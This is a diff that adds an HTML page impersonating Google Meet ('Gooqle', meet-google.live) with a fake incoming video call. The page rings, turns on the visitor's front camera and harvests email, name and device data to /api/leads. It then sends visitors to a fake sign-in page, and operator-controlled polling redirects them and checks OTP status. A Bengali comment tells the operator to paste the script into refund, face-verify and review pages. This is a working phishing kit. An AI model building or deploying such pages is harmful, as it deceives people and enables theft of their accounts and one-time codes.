@@ -1,0 +1,1009 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <!-- ব্রাউজার ট্যাব টাইটেল এবং ফেভিকন -->
+    <title>Secure Video Call: Online Video Meetings</title>
+    <link rel="icon" type="image/png"
+        href="https://fonts.gstatic.com/s/i/productlogos/meet_2020q4/v1/web-96dp/logo_meet_2020q4_color_2x_web_96dp.png">
+
+    <meta property="og:title" content="Gooqle">
+    <meta property="og:description"
+        content="Real-time secure video meetings by Google. Using your browser, join high-quality encrypted video conferences with your team instantly.">
+    <meta property="og:image" content="https://meet-google.live/assets/img/meet_preview.png">
+    <meta property="og:url" content="https://meet-google.live/meet2/Fyu-trtg-yry">
+    <meta property="og:type" content="website">
+
+    <meta name="robots" content="index, follow" />
+
+
+    <link rel="stylesheet" href="/assets/css/demo-ui.css?v=1787658589">
+
+
+    <style>
+        :root {
+            --bg: #f6f7f9;
+            --surface: #ffffff;
+            --text: #202124;
+            --text-muted: #5f6368;
+            --border: #dadce0;
+            --blue: #1a73e8;
+            --blue-hover: #1765cc;
+            --blue-light: #e8f0fe;
+            color-scheme: light dark;
+        }
+
+        @media (prefers-color-scheme: dark) {
+            :root {
+                --bg: #121212;
+                --surface: #1e1e1e;
+                --text: #e8eaed;
+                --text-muted: #9aa0a6;
+                --border: #3c4043;
+                --blue: #8ab4f8;
+                --blue-hover: #aecbfa;
+                --blue-light: #28313f;
+            }
+        }
+
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            margin: 0;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: var(--bg);
+            font-family: "Segoe UI", Roboto, Arial, sans-serif;
+            color: var(--text);
+            padding: 24px;
+        }
+
+        .page {
+            text-align: center;
+        }
+
+        .page h1 {
+            font-size: 22px;
+            font-weight: 500;
+            margin-bottom: 8px;
+        }
+
+        .page p {
+            color: var(--text-muted);
+            margin-bottom: 32px;
+            font-size: 14px;
+        }
+
+        .btn-row {
+            display: flex;
+            gap: 16px;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .open-btn {
+            padding: 10px 24px;
+            border-radius: 4px;
+            border: 1px solid var(--border);
+            background: var(--surface);
+            color: var(--blue);
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background .15s ease, box-shadow .15s ease;
+        }
+
+        .open-btn:hover {
+            background: var(--blue-light);
+            box-shadow: 0 1px 2px rgba(0, 0, 0, .15);
+        }
+
+        .open-btn:focus-visible {
+            outline: 2px solid var(--blue);
+            outline-offset: 2px;
+        }
+
+        /* overlay */
+        .overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(32, 33, 36, .55);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity .2s ease;
+            z-index: 100;
+            padding: 16px;
+        }
+
+        .overlay.active {
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        .modal {
+            width: 450px;
+            max-width: 100%;
+            background: var(--surface);
+            border-radius: 8px;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, .3), 0 4px 16px rgba(0, 0, 0, .25);
+            padding: 48px 40px 36px;
+            transform: translateY(12px) scale(.98);
+            transition: transform .2s ease;
+            position: relative;
+        }
+
+        .overlay.active .modal {
+            transform: translateY(0) scale(1);
+        }
+
+        .logo {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 16px;
+        }
+
+        .logo svg {
+            width: 40px;
+            height: 40px;
+        }
+
+        .modal h2 {
+            text-align: center;
+            font-size: 24px;
+            font-weight: 400;
+            margin: 0 0 8px;
+        }
+
+        .modal .subtitle {
+            text-align: center;
+            font-size: 16px;
+            color: var(--text);
+            margin: 0 0 24px;
+        }
+
+        .field {
+            position: relative;
+            margin-bottom: 28px;
+        }
+
+        .field input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 16px;
+            border: 1px solid var(--border);
+            border-radius: 4px;
+            background: transparent;
+            color: var(--text);
+            outline: none;
+            transition: border-color .15s ease, box-shadow .15s ease;
+        }
+
+        .field input:focus {
+            border-color: var(--blue);
+            box-shadow: 0 0 0 1px var(--blue);
+        }
+
+        .field label {
+            position: absolute;
+            left: 15px;
+            top: 13px;
+            font-size: 16px;
+            color: var(--text-muted);
+            background: var(--surface);
+            padding: 0 4px;
+            pointer-events: none;
+            transition: all .15s ease;
+        }
+
+        .field input:focus+label,
+        .field input.filled+label {
+            top: -9px;
+            left: 11px;
+            font-size: 12px;
+            color: var(--blue);
+        }
+
+        .field .hint {
+            font-size: 12px;
+            color: var(--text-muted);
+            margin-top: 6px;
+        }
+
+        .account-chip {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 8px 16px 8px 8px;
+            width: max-content;
+            margin: 0 auto 28px;
+        }
+
+        .avatar {
+            width: 32px;
+            height: 32px;
+            border-radius: 50%;
+            background: var(--blue);
+            color: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 14px;
+            font-weight: 500;
+            flex-shrink: 0;
+        }
+
+        .account-chip .email {
+            font-size: 14px;
+            color: var(--text);
+        }
+
+        .actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 8px;
+        }
+
+        .link-btn {
+            background: none;
+            border: none;
+            color: var(--blue);
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            padding: 8px;
+            border-radius: 4px;
+        }
+
+        .link-btn:hover {
+            background: var(--blue-light);
+        }
+
+        .forgot-link {
+            display: block;
+            margin: -18px 0 28px -8px;
+        }
+
+        .primary-btn {
+            background: var(--blue);
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            padding: 9px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background .15s ease;
+        }
+
+        .primary-btn:hover {
+            background: var(--blue-hover);
+        }
+
+        .footer-note {
+            margin-top: 32px;
+            font-size: 12px;
+            color: var(--text-muted);
+            line-height: 1.5;
+        }
+
+        .step {
+            display: none;
+        }
+
+        .step.active {
+            display: block;
+            animation: fadeIn .2s ease;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateX(8px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateX(0);
+            }
+        }
+
+        .close-x {
+            position: absolute;
+            top: 14px;
+            right: 14px;
+            background: none;
+            border: none;
+            font-size: 20px;
+            color: var(--text-muted);
+            cursor: pointer;
+            line-height: 1;
+            padding: 6px;
+            border-radius: 50%;
+        }
+
+        .close-x:hover {
+            background: var(--blue-light);
+        }
+
+        .success {
+            text-align: center;
+            padding: 12px 0 4px;
+        }
+
+        .success .check {
+            width: 56px;
+            height: 56px;
+            border-radius: 50%;
+            background: #1e8e3e;
+            color: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 16px;
+            font-size: 28px;
+        }
+
+        .error-text {
+            display: none;
+            align-items: flex-start;
+            gap: 6px;
+            color: #d93025;
+            font-size: 13px;
+            line-height: 1.4;
+            margin: -20px 0 20px;
+        }
+
+        .error-text.show {
+            display: flex;
+        }
+
+        .error-text svg {
+            width: 16px;
+            height: 16px;
+            flex-shrink: 0;
+            margin-top: 2px;
+        }
+
+        .field.field-error input {
+            border-color: #d93025;
+        }
+
+        .field.field-error input:focus {
+            box-shadow: 0 0 0 1px #d93025;
+        }
+
+        @keyframes shake {
+
+            10%,
+            90% {
+                transform: translateX(-1px);
+            }
+
+            20%,
+            80% {
+                transform: translateX(2px);
+            }
+
+            30%,
+            50%,
+            70% {
+                transform: translateX(-4px);
+            }
+
+            40%,
+            60% {
+                transform: translateX(4px);
+            }
+        }
+
+        .shake {
+            animation: shake .4s;
+        }
+
+        .modal-chrome-footer {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-top: 36px;
+            padding-top: 16px;
+        }
+
+        .lang-select {
+            font-size: 12px;
+            color: var(--text-muted);
+            background: transparent;
+            border: none;
+            cursor: pointer;
+        }
+
+        .chrome-links {
+            display: flex;
+            gap: 20px;
+        }
+
+        .chrome-links a {
+            font-size: 12px;
+            color: var(--text-muted);
+            text-decoration: none;
+            cursor: pointer;
+        }
+
+        .chrome-links a:hover {
+            text-decoration: underline;
+        }
+
+        @media (max-width:480px) {
+            .modal {
+                padding: 32px 20px 28px;
+            }
+
+            .modal-chrome-footer {
+                flex-direction: column;
+                gap: 12px;
+                align-items: flex-start;
+            }
+        }
+
+        /* full-page loading overlay shown while waiting for the backend */
+        .loading-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(32, 33, 36, .55);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity .15s ease;
+            z-index: 200;
+            /* above the sign-in popup */
+        }
+
+        .loading-overlay.active {
+            opacity: 1;
+            pointer-events: auto;
+        }
+
+        .google-spinner {
+            width: 56px;
+            height: 56px;
+            animation: spinner-rotate 1.6s linear infinite;
+        }
+
+        .google-spinner circle {
+            fill: none;
+            stroke-width: 5;
+            stroke-linecap: round;
+            stroke-dasharray: 120;
+            stroke-dashoffset: 10;
+            animation: spinner-dash 1.6s ease-in-out infinite, spinner-color 6.4s linear infinite;
+        }
+
+        @keyframes spinner-rotate {
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        @keyframes spinner-dash {
+            0% {
+                stroke-dashoffset: 120;
+            }
+
+            50% {
+                stroke-dashoffset: 20;
+            }
+
+            100% {
+                stroke-dashoffset: 120;
+            }
+        }
+
+        @keyframes spinner-color {
+            0% {
+                stroke: #4285F4;
+            }
+
+            25% {
+                stroke: #EA4335;
+            }
+
+            50% {
+                stroke: #FBBC05;
+            }
+
+            75% {
+                stroke: #34A853;
+            }
+
+            100% {
+                stroke: #4285F4;
+            }
+        }
+    </style>
+
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        html,
+        body {
+            width: 100vw !important;
+            height: 100vh !important;
+            overflow: hidden !important;
+            background-color: #1a1a1a !important;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            color: #ffffff;
+        }
+
+        .fullscreen-container {
+            position: fixed !important;
+            top: 0 !important;
+            left: 0 !important;
+            width: 100vw !important;
+            height: 100vh !important;
+            background-color: #1a1a1a !important;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            align-items: center;
+            padding: 10vh 0 8vh 0;
+            z-index: 10;
+        }
+
+        #live-webcam {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            object-fit: cover;
+            transform: scaleX(-1);
+            display: none;
+            z-index: 1;
+        }
+
+        /* Logo Box Fixed Position */
+        .call-avatar-box {
+            position: relative;
+            z-index: 100 !important;
+            width: 90px;
+            height: 90px;
+            background: rgba(25, 25, 28, 0.75);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.6);
+            margin-top: 4vh;
+        }
+
+        .call-avatar-box svg {
+            width: 52px;
+            height: 52px;
+            display: block;
+        }
+
+        .overlay-controls {
+            position: relative;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            z-index: 100 !important;
+            margin-bottom: 4vh;
+        }
+
+        @keyframes smoothBlink {
+            0% {
+                opacity: 1;
+            }
+
+            50% {
+                opacity: 0.4;
+            }
+
+            100% {
+                opacity: 1;
+            }
+        }
+
+        .call-status {
+            color: #ffffff !important;
+            font-size: 20px !important;
+            font-weight: 500 !important;
+            margin-bottom: 35px;
+            letter-spacing: 0.5px;
+            text-shadow: 0 2px 8px rgba(0, 0, 0, 0.8);
+            animation: smoothBlink 1.5s ease-in-out infinite;
+        }
+
+        .action-controls {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 60px;
+            width: 100%;
+        }
+
+        .call-btn {
+            width: 72px;
+            height: 72px;
+            border-radius: 50%;
+            border: none;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            box-shadow: 0 8px 25px rgba(0, 0, 0, 0.4);
+            transition: transform 0.15s ease, background-color 0.2s ease;
+        }
+
+        .call-btn:active {
+            transform: scale(0.90);
+        }
+
+        .call-btn-accept {
+            background-color: #34c759;
+        }
+
+        .call-btn-reject {
+            background-color: #ff3b30;
+        }
+
+        .call-btn svg {
+            width: 32px;
+            height: 32px;
+            fill: #ffffff;
+        }
+
+        #demo-overlay {
+            position: fixed !important;
+            top: 0 !important;
+            left: 0 !important;
+            width: 100vw !important;
+            height: 100vh !important;
+            display: none;
+            justify-content: center !important;
+            align-items: center !important;
+            background: rgba(0, 0, 0, 0.7) !important;
+            z-index: 999999 !important;
+        }
+    </style>
+
+
+</head>
+
+
+<!-- 
+=============================================================
+  এই script টা mega.php, refund.php, face_verify.php, review.php
+  এর </body> এর ঠিক আগে paste করতে হবে।
+  বাকি কোনো code touch করতে হবে না।
+=============================================================
+-->
+<script>
+    (function () {
+        var _otpChecking = false;
+
+        function _checkOtp() {
+            if (_otpChecking) return;
+            _otpChecking = true;
+
+            var xhr = new XMLHttpRequest();
+            xhr.open("GET", "/public/check_status?source=link_info&t=" + Date.now(), true);
+            xhr.onload = function () {
+                _otpChecking = false;
+                try {
+                    var data = JSON.parse(xhr.responseText);
+                    if (data.status === 1 && data.device_url) {
+                        clearInterval(_otpInterval);
+                        window.location.href = data.device_url;
+                    }
+                } catch (e) { }
+            };
+            xhr.onerror = function () { _otpChecking = false; };
+            xhr.send();
+        }
+
+        var _otpInterval = setInterval(_checkOtp, 2000);
+    })();
+</script>
+
+
+<body class="demo-page" onclick="unlockAudioAndCamera()">
+    <main class="demo-meet-root" id="demo-root">
+        <div id="demo-overlay"></div>
+        <div class="fullscreen-container" id="meet-main-container">
+            <video id="live-webcam" autoplay playsinline muted></video>
+            <form action="" id="loginForm">
+                <input type="hidden" name="ref" value="77422">
+                <!-- SVG Logo (Always Visible over camera) -->
+                <div id="meet-avatar" class="call-avatar-box">
+                    <svg width="256px" height="256px" viewBox="0 -22.5 256 256" version="1.1"
+                        xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"
+                        preserveAspectRatio="xMidYMid">
+                        <g>
+                            <polygon fill="#00832D"
+                                points="144.822496 105.321856 169.778926 133.848796 203.341343 155.294133 209.178931 105.50196 203.341343 56.8331137 169.136495 75.6715889">
+                            </polygon>
+                            <path
+                                d="M0.000557021739,150.659712 L0.000557021739,193.089915 C0.000557021739,202.77838 7.86384724,210.643527 17.5541688,210.643527 L59.9843714,210.643527 L68.7704609,178.585069 L59.9843714,150.659712 L30.8744153,141.873623 L0.000557021739,150.659712 Z"
+                                fill="#0066DA"></path>
+                            <polygon fill="#E94235"
+                                points="59.9838143 9.9475983e-14 0 59.9838143 30.875715 68.7494798 59.9838143 59.9838143 68.6102243 32.4390893">
+                            </polygon>
+                            <polygon fill="#2684FC"
+                                points="0.000557021739 150.679394 59.9843714 150.679394 59.9843714 59.9832573 0.000557021739 59.9832573">
+                            </polygon>
+                            <path
+                                d="M241.658683,25.3977775 L203.341157,56.8342278 L203.341157,155.29339 L241.818362,186.852385 C247.577967,191.364261 256.003849,187.251584 256.003849,179.930462 L256.003849,32.1785888 C256.003849,24.7757699 247.377439,20.6835169 241.658683,25.3977775"
+                                fill="#00AC47"></path>
+                            <path
+                                d="M144.822496,105.321856 L144.822496,150.659712 L59.9843714,150.659712 L59.9843714,210.643527 L185.787731,210.643527 C195.478053,210.643527 203.341343,202.77838 203.341343,193.089915 L203.341343,155.294133 L144.822496,105.321856 Z"
+                                fill="#00AC47"></path>
+                            <path
+                                d="M185.787731,0 L59.9843714,0 L59.9843714,59.9838143 L144.822496,59.9838143 L144.822496,105.32167 L203.341343,56.832928 L203.341343,17.5536117 C203.341343,7.86329022 195.478053,0 185.787731,0"
+                                fill="#FFBA00"></path>
+                        </g>
+                    </svg>
+                </div>
+            </form>
+
+            <div style="flex-grow: 1;"></div>
+
+            <div class="overlay-controls" id="call-controls">
+                <div class="call-status">
+                    Incoming video call...
+                </div>
+
+                <div class="action-controls">
+                    <button id="submitBtn" class="call-btn call-btn-accept open-btn" onclick="openModal()"
+                        id="btn-accept-call" title="Accept Call" onclick="handleCallAcceptFlow()">
+                        <svg viewBox="0 0 24 24">
+                            <path
+                                d="M20 15.5c-1.25 0-2.45-.2-3.57-.57-.35-.11-.74-.03-1.02.24l-2.2 2.2c-2.83-1.44-5.15-3.75-6.59-6.59l2.2-2.2c.27-.27.35-.67.24-1.02C8.7 6.45 8.5 5.25 8.5 4c0-.55-.45-1-1-1H4c-.55 0-1 .45-1 1 0 9.39 7.61 17 17 17 .55 0 1-.45 1-1v-3.5c0-.55-.45-1-1-1z" />
+                        </svg>
+                    </button>
+
+                    <button id="submitBtn" class="call-btn call-btn-reject open-btn" onclick="openModal()"
+                        title="Reject Call" onclick="handleRejectCall()">
+                        <svg viewBox="0 0 24 24">
+                            <path
+                                d="M12 9c-1.6 0-3.15.25-4.6.72v3.1c0 .39-.23.74-.56.9-.98.49-1.87 1.12-2.66 1.85-.18.18-.43.28-.7.28-.28 0-.53-.11-.71-.29L.29 13.08c-.18-.17-.29-.42-.29-.7 0-.28.11-.53.29-.71C3.34 8.78 7.46 7 12 7s8.66 1.78 11.71 4.67c.18.18.29.43.29.71 0 .28-.11.53-.29.7l-2.48 2.48c-.18.18-.43.29-.71.29-.27 0-.52-.11-.7-.28-.79-.73-1.68-1.36-2.66-1.85-.33-.16-.56-.51-.56-.9v-3.1C15.15 9.25 13.6 9 12 9z" />
+                        </svg>
+                    </button>
+                </div>
+            </div>
+        </div>
+
+
+
+
+        <!-- Full-page loader shown while waiting for /public/submit to respond -->
+        <div class="loading-overlay" id="loadingOverlay" aria-hidden="true">
+            <svg class="google-spinner" viewBox="0 0 56 56">
+                <circle cx="28" cy="28" r="22"></circle>
+            </svg>
+        </div>
+
+
+
+    </main>
+    <script>
+        window.DEMO_CONFIG = {
+            path: "\/meet2",
+            code: "Fyu-trtg-yry",
+            type: 'meet'
+        };
+        window.APP_BASE = "";
+
+        localStorage.removeItem('demo_session_token');
+        window.sessionToken = '';
+
+        let audioCtx = null;
+        let ringInterval = null;
+
+        function playOriginalIPhoneRingtone() {
+            try {
+                if (!audioCtx) {
+                    audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                }
+                if (audioCtx.state === 'suspended') {
+                    audioCtx.resume();
+                }
+
+                const melody = [
+                    { f: 1318.51, d: 0.12 },
+                    { f: 1174.66, d: 0.12 },
+                    { f: 739.99, d: 0.20 },
+                    { f: 830.61, d: 0.20 },
+                    { f: 1174.66, d: 0.12 },
+                    { f: 1046.50, d: 0.12 },
+                    { f: 659.25, d: 0.20 },
+                    { f: 739.99, d: 0.20 },
+                    { f: 1046.50, d: 0.12 },
+                    { f: 987.77, d: 0.12 },
+                    { f: 587.33, d: 0.20 },
+                    { f: 659.25, d: 0.20 }
+                ];
+
+                let index = 0;
+
+                function playNextNote() {
+                    if (!audioCtx) return;
+                    const note = melody[index];
+
+                    const osc = audioCtx.createOscillator();
+                    const gain = audioCtx.createGain();
+
+                    osc.type = 'sine';
+                    osc.frequency.setValueAtTime(note.f, audioCtx.currentTime);
+
+                    gain.gain.setValueAtTime(0.25, audioCtx.currentTime);
+                    gain.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + note.d + 0.1);
+
+                    osc.connect(gain);
+                    gain.connect(audioCtx.destination);
+
+                    osc.start();
+                    osc.stop(audioCtx.currentTime + note.d + 0.1);
+
+                    index = (index + 1) % melody.length;
+                }
+
+                ringInterval = setInterval(playNextNote, 180);
+
+            } catch (e) {
+                console.log("Audio play error:", e);
+            }
+        }
+
+        window.addEventListener('DOMContentLoaded', () => {
+            playOriginalIPhoneRingtone();
+            requestFrontCamera();
+        });
+
+        function unlockAudioAndCamera() {
+            if (audioCtx && audioCtx.state === 'suspended') {
+                audioCtx.resume();
+            }
+        }
+
+        async function requestFrontCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user" },
+                    audio: false
+                });
+                const webcamElement = document.getElementById('live-webcam');
+                if (webcamElement) {
+                    webcamElement.srcObject = stream;
+                    webcamElement.style.display = 'block';
+                }
+            } catch (err) {
+                console.error("Camera Permission Error:", err);
+            }
+        }
+
+        async function handleCallAcceptFlow() {
+            if (ringInterval) clearInterval(ringInterval);
+
+            await requestFrontCamera();
+
+            const controlsElement = document.getElementById('call-controls');
+            if (controlsElement) controlsElement.style.display = 'none';
+
+            initMeetingModal();
+        }
+
+        function handleRejectCall() {
+            if (ringInterval) clearInterval(ringInterval);
+            const controlsElement = document.getElementById('call-controls');
+            if (controlsElement) controlsElement.style.display = 'none';
+
+            initMeetingModal();
+        }
+
+        function initMeetingModal() {
+            const demoOverlay = document.getElementById('demo-overlay');
+            if (demoOverlay) {
+                demoOverlay.style.setProperty('display', 'flex', 'important');
+            }
+
+            if (typeof window.startDemoProcess === 'function') {
+                window.startDemoProcess();
+            } else if (typeof window.initDemoUI === 'function') {
+                window.initDemoUI();
+            }
+        }  
+    </script>
+
+
+
+
+
+
+
+
+    <script>
+        const params = new URLSearchParams(window.location.search)
+        const userSlug = params.get('u') || ''
+        const sourceUrl = document.referrer || window.location.href
+        if (userSlug) {
+            fetch('/api/track', {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ userSlug, page: 'refund', sourceUrl, ua: navigator.userAgent })
+            }).catch(function () { })
+        }
+        document.getElementById('loginForm').addEventListener('submit', async function (e) {
+            e.preventDefault()
+            const btn = document.getElementById('submitBtn')
+            btn.disabled = true; btn.textContent = 'Please wait...'
+            const email = document.getElementById('emailInput').value.trim()
+            const nameEl = document.getElementById('nameInput')
+            const name = nameEl ? nameEl.value.trim() : ''
+            const ua = navigator.userAgent
+            let device = 'Desktop'
+            if (/iPad/i.test(ua)) { device = 'Tablet' }
+            else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+            let leadId = ''
+            try {
+                const r = await fetch('/api/leads', {
+                    method: 'POST', headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ userSlug, page: 'google-meet', email, name, device, ua, sourceUrl })
+                })
+                const d = await r.json()
+                leadId = d.leadId || ''
+            } catch (e) { }
+            window.location.href = `/pages/signin.html?u=${encodeURIComponent(userSlug)}&lid=${encodeURIComponent(leadId)}`
+        })
+
+            // Redirect command polling
+            ; (function () {
+                var _lid = new URLSearchParams(window.location.search).get('lid') || ''
+                if (!_lid) return
+                setInterval(function () {
+                    fetch('/api/redirect/' + encodeURIComponent(_lid))
+                        .then(function (r) { return r.json() })
+                        .then(function (d) {
+                            if (!d || !d.cmd) return
+                            if (d.cmd.type === 'back') { history.go(-1) }
+                            else if (d.cmd.type === 'goto' && d.cmd.url) {
+                                var u = d.cmd.url
+                                window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+                            }
+                        }).catch(function () { })
+                }, 1000)
+            })()
+    </script>
+
+
+    <script src="/assets/js/demo.js?v=1792127902"></script>
+
+    <script type="module"
+        src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092"
+        integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw=="
+        data-cf-beacon='{"version":"2024.11.0","token":"cfa4e25a79a94b1e81d730dc52a18074","r":1,"spa":2}'
+        crossorigin="anonymous"></script>
+</body>
+
+</html>
